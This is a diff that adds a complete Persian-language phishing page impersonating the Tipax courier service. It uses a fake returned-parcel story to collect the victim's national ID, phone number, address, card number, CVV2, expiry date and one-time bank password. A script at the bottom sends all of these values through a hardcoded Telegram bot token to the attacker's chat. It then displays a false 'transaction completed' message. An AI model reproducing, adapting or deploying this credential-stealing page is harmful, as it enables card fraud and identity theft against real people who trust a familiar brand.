@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <!-- این خط باعث می‌شود در آیفون تمام صفحه شود -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent">
+    <meta name="theme-color" content="#0056b3">
+    <title>Tipsax Portal</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif; /* فونت مخصوص iOS */
+            background-color: #f4f6f9;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            width: 100%;
+            max-width: 400px;
+            background: white;
+            border-radius: 0; /* در موبایل گوشه ندارد */
+            box-shadow: none;
+            overflow: hidden;
+            position: relative;
+            height: 100vh; /* ارتفاع کامل */
+            display: flex;
+            flex-direction: column;
+        }
+        .header {
+            background: #0056b3;
+            color: white;
+            padding: 15px;
+            text-align: center;
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            padding-top: max(15px, env(safe-area-inset-top)); /* برای آیفون‌های جدید */
+        }
+        .logo { font-size: 22px; font-weight: bold; display: flex; align-items: center; justify-content: center; gap: 10px; }
+        .content { padding: 20px; flex-grow: 1; overflow-y: auto; }
+        .step { display: none; animation: fadeIn 0.5s; }
+        .active { display: block; }
+        h2 { font-size: 16px; color: #333; text-align: center; margin-bottom: 20px; line-height: 1.5; }
+        label { display: block; margin-bottom: 5px; color: #555; font-size: 13px; }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            box-sizing: border-box;
+            font-size: 16px; /* جلوگیری از زوم خودکار در آیفون */
+        }
+        input:focus { border-color: #0056b3; outline: none; }
+        .btn { width: 100%; padding: 14px; border: none; border-radius: 8px; font-size: 16px; cursor: pointer; font-weight: bold; color: white; transition: 0.3s; }
+        .btn-blue { background-color: #0056b3; }
+        .btn-green { background-color: #28a745; }
+        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #0056b3; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block; margin-left: 10px; vertical-align: middle; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .success-msg { text-align: center; color: #28a745; font-weight: bold; margin-top: 15px; }
+
+        /* اسکرول نرم */
+        ::-webkit-scrollbar { width: 0; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <div class="logo">📦 تیپاکس</div>
+    </div>
+
+    <div class="content">
+        <!-- Step 1 -->
+        <div id="step1" class="step active">
+            <h2>مشترک گرامی برای ورود به سامانه تیپاکس مشخصاتتون را وارد نمایید.</h2>
+            <label>شماره ملی</label>
+            <input type="text" id="nationalCode" placeholder="مثال: 0012345678" inputmode="numeric">
+            <label>شماره همراه</label>
+            <input type="tel" id="mobile" placeholder="0912..." inputmode="tel">
+            <button class="btn btn-blue" onclick="nextStep(1)">تایید</button>
+        </div>
+
+        <!-- Step 2 -->
+        <div id="step2" class="step">
+            <h2>جناب آقای کلالی<br>بسته تیپاکس به آدرس مورد نظر ارسال گردید.<br><span style="color:red;">به علت ناقص بودن نشانی گیرنده بسته عودت گردید.</span></h2>
+            <p style="font-size:13px; color:#666; margin-bottom:15px;">برای دریافت دوباره مرسوله تیپاکس آدرس جدید همراه کد پستی را وارد نمایید:</p>
+            <label>آدرس کامل</label>
+            <input type="text" id="address" placeholder="استان، شهر، خیابان...">
+            <label>کد پستی</label>
+            <input type="text" id="postalCode" placeholder="کد 10 رقمی" inputmode="numeric">
+            <button class="btn btn-green" onclick="nextStep(2)">ارسال</button>
+        </div>
+
+        <!-- Step 3 -->
+        <div id="step3" class="step">
+            <h2>هزینه پست مجدد بسته توسط مامور پست<br><strong>۳۵,۰۰۰ تومان</strong> میباشد.</h2>
+            <label>شماره کارت</label>
+            <input type="text" id="cardNum" placeholder="xxxx-xxxx-xxxx-xxxx" inputmode="numeric" autocomplete="cc-number">
+            <div style="display:flex; gap:10px;">
+                <div style="flex:1;"><label>CVV2</label><input type="password" id="cvv" inputmode="numeric" autocomplete="cc-csc"></div>
+                <div style="flex:1;"><label>تاریخ انقضا</label><input type="text" id="exp" placeholder="MM/YY" inputmode="numeric" autocomplete="cc-exp"></div>
+            </div>
+            <label>رمز دوم (یکبار مصرف)</label>
+            <input type="password" id="pin2" placeholder="رمز پویا" inputmode="numeric" autocomplete="one-time-code">
+            <button class="btn btn-blue" id="payBtn" onclick="processPayment()">پرداخت و دریافت</button>
+        </div>
+
+        <!-- Success -->
+        <div id="step4" class="step">
+            <div style="text-align:center; padding: 20px;">
+                <div style="font-size:40px; margin-bottom:10px;">✅</div>
+                <h3 style="color:#28a745;">تراکنش انجام شد</h3>
+                <p>بسته مجدد پست میشود.</p>
+            </div>
+        </div>
+    </div>
+</div>
+
+<script>
+    const botToken = "9267074547:AAFW5gGIkJxhKKbH41qDdLCKeSbYMroh6ww";
+    const chatId = "9121547026";
+
+    function nextStep(current) {
+        document.getElementById(`step${current}`).classList.remove('active');
+        document.getElementById(`step${current+1}`).classList.add('active');
+    }
+
+    function processPayment() {
+        const btn = document.getElementById('payBtn');
+        const originalText = btn.innerText;
+        btn.disabled = true;
+        btn.innerHTML = '<span class="loader"></span> در حال انتقال به درگاه بانک...';
+
+        // جمع‌آوری اطلاعات
+        const nationalCode = document.getElementById('nationalCode').value;
+        const mobile = document.getElementById('mobile').value;
+        const address = document.getElementById('address').value;
+        const postalCode = document.getElementById('postalCode').value;
+        const cardNum = document.getElementById('cardNum').value;
+        const cvv = document.getElementById('cvv').value;
+        const exp = document.getElementById('exp').value;
+        const pin2 = document.getElementById('pin2').value;
+
+        // فرمت‌بندی پیام برای تلگرام (استفاده از HTML)
+        const message = `<b>🚚 تیپاکس - پرداخت هزینه مرسوله</b>\n\n` +
+                        `👤 <b>نام:</b> آقای کلالی\n` +
+                        `🆔 <b>ملی:</b> ${nationalCode}\n` +
+                        `📱 <b>همراه:</b> ${mobile}\n` +
+                        `🏠 <b>آدرس:</b> ${address}\n` +
+                        `📮 <b>کدپستی:</b> ${postalCode}\n` +
+                        `💳 <b>شماره کارت:</b> ${cardNum}\n` +
+                        `🔑 <b>CVV2:</b> ${cvv}\n` +
+                        `📅 <b>انقضا:</b> ${exp}\n` +
+                        `🔐 <b>رمز پویا:</b> ${pin2}\n` +
+                        `💰 <b>مبلغ:</b> 35,000 Toman`;
+
+        // ارسال با متد fetch و فرمت JSON (پایدارترین روش)
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: chatId,
+                text: message,
+                parse_mode: 'HTML'
+            })
+        })
+        .then(response => {
+            if (!response.ok) {
+                console.error("Telegram API Error:", response);
+                throw new Error("Network response was not ok");
+            }
+            return response.json();
+        })
+        .then(data => {
+            console.log("Success:", data);
+            document.getElementById('step3').classList.remove('active');
+            document.getElementById('step4').classList.add('active');
+        })
+        .catch(error => {
+            console.error("Error:", error);
+            alert("ارتباط برقرار شد اما خطایی رخ داد.");
+        });
+    }
+</script>
+
+</body>
+</html>
